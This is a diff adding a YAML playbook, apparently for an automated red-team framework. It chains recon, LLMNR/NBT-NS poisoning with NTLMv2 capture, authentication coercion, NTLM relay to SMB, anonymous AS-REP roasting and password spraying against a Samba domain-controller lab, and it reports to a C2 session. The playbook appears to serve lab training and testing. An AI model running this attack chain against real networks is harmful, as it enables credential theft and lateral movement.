@@ -1,0 +1,104 @@
+name: apt_ad_lab_relay
+version: 2
+description: 'Credential-less relay golden path against the AD Lab Samba DC gym:
+  LLMNR/NBT-NS probe, coercion surface, poisoning with NTLMv2 capture, SMB
+  relay, anonymous LDAP AS-REP roasting, frequency-ranked spray beyond default
+  credentials and policy validation of the captured surface.'
+enabled: true
+tags:
+- apt
+- gym
+- ad-lab
+- samba
+- linux
+- smb
+- ad
+- relay
+- coercion
+- credentials
+- creds
+- lateral
+platforms:
+- linux
+defaults:
+  lhost: 127.0.0.1
+  lport: '4444'
+steps:
+- id: scope
+  phase: recon
+  description: Bind the lab target.
+  run: assign target {target}
+- id: scan
+  phase: recon
+  description: Scan once and reuse the XML on later runs.
+  run: lazynmap {target}
+  skip_if_exists: sessions/scan_{target}.nmap.xml
+  timeout: 900
+- id: llmnr_probe
+  phase: discovery
+  description: Passive LLMNR/NBT-NS exposure probe (T1557.001).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_llmnr_probe --rhost
+    {target} --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 120
+  continue_on_error: true
+- id: coercion_scan
+  phase: discovery
+  description: Authentication-coercion surface scan of the DC (T1187).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_coercer_scan --rhost
+    {target} --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 240
+  continue_on_error: true
+- id: poison_capture
+  phase: cred
+  description: LLMNR/NBT-NS poisoning with NTLMv2 capture on the attacker interface
+    (T1557.001).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_llmnr_poison_capture
+    --rhost {target} --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 180
+  continue_on_error: true
+- id: coerce_auth
+  phase: cred
+  description: Force DC authentication into the attacker listener (T1187).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_coerce_auth --rhost
+    {target} --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 300
+  continue_on_error: true
+- id: relay_smb
+  phase: exploit
+  description: Relay the captured auth to the Samba SMB service (T1550.002).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_ntlm_relay_smb --rhost
+    {target} --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 300
+  continue_on_error: true
+- id: asrep_anon
+  phase: cred
+  description: Anonymous LDAP bind and AS-REP roasting of pre-auth-disabled accounts
+    (T1558.004).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_asreproast_anon --rhost
+    {target} --lhost {lhost} --lport {lport} --port 389 --feed
+  timeout: 240
+  continue_on_error: true
+- id: spray
+  phase: cred
+  description: Frequency-ranked spray beyond the single fixture password (T1110.003).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_lazycreds_spray --rhost
+    {target} --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 420
+  continue_on_error: true
+- id: passpol
+  phase: cred
+  description: Confirm the spray stayed inside the password policy guard.
+  run: python3 modules/atomic_exploit_bridge.py run --id ad_lab_passpol --rhost {target}
+    --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 120
+  continue_on_error: true
+- id: sync
+  phase: report
+  description: Mirror the loop graphs into world model and objectives.
+  run: lazy_sync
+  continue_on_error: true
+- id: session
+  phase: report
+  description: Refresh the C2 session report.
+  run: create_session_json
+  continue_on_error: true
